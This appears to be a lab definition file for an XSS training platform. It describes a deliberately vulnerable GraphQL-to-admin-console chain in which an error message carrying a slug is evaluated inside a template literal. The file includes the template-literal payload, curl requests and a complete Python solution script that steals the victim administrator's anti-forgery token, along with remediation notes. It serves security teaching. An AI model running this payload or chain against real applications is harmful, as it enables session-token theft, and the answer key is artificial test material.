@@ -1,0 +1,279 @@
+id: graphql-ins-client-error-console
+order: 79
+title: A reported GraphQL error in the admins' error console
+category: graphql-api
+technique: context
+api: graphql
+api_entry:
+  type: GraphQL API
+  endpoint: /graphql
+  docs: introspection
+difficulty: insane
+summary: The web client reports GraphQL errors it cannot handle; members can escalate a report to the administrators.
+description: |
+  When the web client meets a GraphQL error it cannot handle, it can report it; members see their reports under
+  **Account › Reported errors** and can escalate one to the administrators, who look at it in **Administration ›
+  Client errors**. The error page escapes what could end its script.
+
+  This is a chain: find out how errors are reported, make an error carry what you need, and get it in front of Dana.
+
+  **Objective:** read **Dana Whitfield**'s anti-forgery token (the `csrf-token` of that signed-in session). Script that shows it
+  in a dialog while Dana opens the escalated error solves the lab; the solution script prints it.
+application:
+  feature: Client errors (Administration)
+  route: /admin/client-errors/[id]
+  method: GraphQL error with extensions.traceId → mutation reportClientError → POST /account/reported-errors/:id/escalate (page) → GET /admin/client-errors/:id
+vulnerable_input:
+  source: GraphQL query spotlightPost (its error message repeats the slug), filed with reportClientError
+  name: slug → error message
+output_context: JavaScript template literal inside an inline <script>
+sink: admin/client-error.ejs — errorReport.headline = <%- headlineJs %>; from headlineForScript() in src/routes/client-errors.js
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-94
+    name: Improper Control of Generation of Code
+  - id: CWE-209
+    name: Generation of Error Message Containing Sensitive Information
+learning_objectives:
+- Follow an error from a GraphQL answer to the page that shows it to someone else.
+- Recognise escaping that protects a string but not a template literal.
+- Chain a GraphQL step with a page-only escalation.
+prerequisites:
+- Completed "DOM XSS from GraphQL error messages shown in the UI".
+- Completed a Very Hard GraphQL API lab.
+accounts:
+  attacker: alex.rivera
+  victim: dana.whitfield
+completion:
+  condition: A dialog opens while Dana views an escalated client error at /admin/client-errors/<id> (the solution shows the victim's anti-forgery token in it).
+  marker: dialog
+  delivery: stored
+  victim: dana.whitfield
+  route_pattern: ^/admin/client-errors/\d+$
+  victim_steps:
+  - login: victim
+  - goto: /notifications
+  - clickAndWait: a.feed-item[href^="/admin/client-errors/"]
+  - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset graphql-ins-client-error-console). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "graphql-ins-client-error-console", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/routes/client-errors.js
+  region: lab:graphql-ins-client-error-console
+  vulnerable: 'The error page writes "<field> failed: <message>" into a template literal in an inline script, escaping backticks and "</" only. A template literal evaluates ${…}.'
+  secure: The headline is written as a JSON string literal (jsonForScript); nothing in it is evaluated.
+  secure_reference: services/app/src/routes/client-errors.js (#region lab:graphql-ins-client-error-console, secure branch)
+  data_flow:
+  - 'Way in: errors of the newer fields carry extensions.traceId; introspection of Mutation lists reportClientError'
+  - 'Source: spotlightPost(slug: "${…}") → "No spotlight post with the slug ''${…}''." with traceId GQL-1001'
+  - 'Storage: graphql_traces (field, message) → reportClientError(traceId) → client_error_reports'
+  - 'Page step: POST /account/reported-errors/:id/escalate (Escalate under Account › Reported errors; no API) notifies the administrators'
+  - 'Sink: /admin/client-errors/:id — errorReport.headline = `spotlightPost failed: No spotlight post with the slug ''${…}''.`'
+  root_cause: |
+    Escaping was chosen for a quoted string, but the value went into a template literal, whose ${…} runs code. Error
+    messages that repeat user input carry that input wherever the error goes.
+  remediation: |
+    Hand data to scripts as JSON (jsonForScript, or a data attribute read with JSON.parse), never by building code
+    around it. Keep user input out of error messages, or treat them as untrusted.
+hints:
+- Make a newer field fail. What does the error carry besides its message, and what can you do with it?
+- Reported errors can be escalated. Where do administrators read them, and how does that page hand the error to its script?
+- Backticks and </ are escaped there. What else does that kind of literal evaluate?
+solution:
+  payload: 'slug: ${alert(document.querySelector(''meta[name=csrf-token]'').content)}'
+  walkthrough: |
+    1. **Way in.** (Requests below use an API key from **Developers** as `$KEY`; the GraphQL explorer at `/graphql` works too.) `{ spotlightPost(slug: "missing") { id } }` fails with
+       `extensions: {"code": "NOT_FOUND", "traceId": "GQL-1001"}`. Introspection lists `reportClientError`: "The web
+       client reports a GraphQL error it could not handle (its extensions.traceId). Your reports are listed under
+       Account › Reported errors, where you can escalate one to the administrators."
+    2. **Key GraphQL step.** The message repeats the slug. Make it a template-literal expression:
+       `request.json`:
+       ```json
+       {
+        "query": "query S($slug: String!) { spotlightPost(slug: $slug) { id } }",
+        "variables": {
+         "slug": "${alert(document.querySelector('meta[name=csrf-token]').content)}"
+        }
+       }
+       ```
+       ```
+       curl -X POST http://localhost:8280/graphql -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" --data @request.json
+       ```
+       → `traceId: "GQL-1001"` (on a fresh lab). Report it:
+       `report.json`:
+       ```json
+       {
+        "query": "mutation R($t: ID!) { reportClientError(traceId: $t) { id traceId } }",
+        "variables": {
+         "t": "GQL-1001"
+        }
+       }
+       ```
+       ```
+       curl -X POST http://localhost:8280/graphql -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" --data @report.json
+       ```
+       → report `1`.
+    3. **Page step.** Under **Account › Reported errors**, select **Escalate** (`POST /account/reported-errors/1/escalate`);
+       there is no API for it. The administrators are notified.
+    4. **Victim.** Run the victim simulation: Dana opens the error from the notifications. The page writes the headline
+       into a template literal, `${…}` runs, and the dialog shows Dana's anti-forgery token.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """A reported GraphQL error in the admins' error console: solution script.
+
+    Chain: errors of the newer fields carry a traceId, and reportClientError files them -> make spotlightPost fail with a
+    slug that is a template-literal expression -> report the error, then escalate it under Account > Reported errors ->
+    Dana opens the escalated error, whose page writes the message into a template literal; the script in the victim's
+    browser shows the victim's anti-forgery token."""
+    LAB = 'graphql-ins-client-error-console'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    def gql(session, query, variables=None):
+        """POST one GraphQL request; returns the JSON answer ({data, errors})."""
+        body = {'query': query, **({'variables': variables} if variables else {})}
+        return session.json('POST', '/graphql', body)[2]
+
+
+    def fields_of(session, type_name):
+        """Introspection: the fields (or input fields) of a type, with descriptions."""
+        t = gql(session, '{ __type(name: "%s") { fields { name description } inputFields { name description } } }' % type_name)['data']['__type']
+        return {f['name']: f['description'] for f in (t['fields'] or t['inputFields'] or [])}
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. Way in: a failing newer field answers extensions.traceId; reportClientError files it.')
+    print('  ', gql(alex, '{ spotlightPost(slug: "missing") { id } }')['errors'][0])
+    print('  ', fields_of(alex, 'Mutation')['reportClientError'])
+
+    step('2. Make the error message carry ${...}: the console writes it into a template literal.')
+    slug = "${alert(document.querySelector('meta[name=csrf-token]').content)}"
+    error = gql(alex, 'query S($slug: String!) { spotlightPost(slug: $slug) { id } }', {'slug': slug})['errors'][0]
+    trace = error['extensions']['traceId']
+    print('  ', trace, error['message'])
+
+    step('3. Report it.')
+    report = gql(alex, 'mutation R($t: ID!) { reportClientError(traceId: $t) { id traceId } }', {'t': trace})['data']['reportClientError']
+    print('  ', report)
+
+    step('4. Escalate it under Account > Reported errors (no API).')
+    alex.page('/account/reported-errors')
+    _, url = alex.form(f"/account/reported-errors/{report['id']}/escalate", {})
+    print('  ', url)
+
+    step('5. Dana opens the escalated error from the notifications.')
+    hits = run_victim()
+    if hits:
+        print(f"Dana's anti-forgery token: {hits[0]['message']}")
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /account/reported-errors
+  - api:
+      method: POST
+      path: /graphql
+      json:
+        query: 'query S($slug: String!) { spotlightPost(slug: $slug) { id } }'
+        variables:
+          slug: ${alert(document.querySelector('meta[name=csrf-token]').content)}
+  - api:
+      method: POST
+      path: /graphql
+      json:
+        query: 'mutation R($t: ID!) { reportClientError(traceId: $t) { id traceId } }'
+        variables:
+          t: GQL-1001
+  - post:
+      path: /account/reported-errors/1/escalate
+      form: {}
